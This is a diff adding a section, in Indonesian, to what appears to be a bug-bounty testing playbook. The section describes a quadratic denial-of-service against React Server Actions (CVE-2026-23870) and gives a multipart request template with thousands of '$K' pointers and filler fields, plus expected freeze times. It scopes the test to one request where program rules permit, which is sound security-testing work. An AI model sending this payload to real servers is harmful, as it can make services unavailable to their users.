@@ -76,6 +76,32 @@ curl -s -X POST https://$TARGET/target-page \
 
 ---
 
+## Phase 2b — Server Action FormData quadratic DoS (CVE-2026-23870)
+
+React 19.0–19.2 (<19.0.6 / <19.1.7 / <19.2.6): setiap `$K` pointer memindai
+seluruh field request; tidak ada cap jumlah pointer/field. 10k × 10k = 100 juta
+string check, sinkron di event loop.
+
+```http
+POST /any-page-with-server-action HTTP/1.1
+Content-Type: multipart/form-data; boundary=B
+
+$ACTION_0:0 = {"id":"<action-id>"}
+$ACTION_0:2 = ["$Knomatch0", ... ,"$Knomatch9999"]
+filler_0 = x
+...
+filler_9999 = x
+```
+
+- Action ID ada di HTML/JS halaman; action publik = tanpa login.
+- Rebuild terjadi **sebelum** auth/CSRF/origin check.
+- ~900KB → ~4 detik freeze (laptop), ~10 detik di belakang LB; 3x → 503.
+- **Policy gate:** hanya 1 request, timeout 10s, dan hanya jika
+  `PROGRAM-RULES.md` mengizinkan DoS. Jika tidak → catat lead, jangan kirim.
+- Fix: React memakai satu pass + menghapus field yang sudah dipakai.
+
+---
+
 ## Phase 3 — Middleware Auth Bypass
 
 ```bash
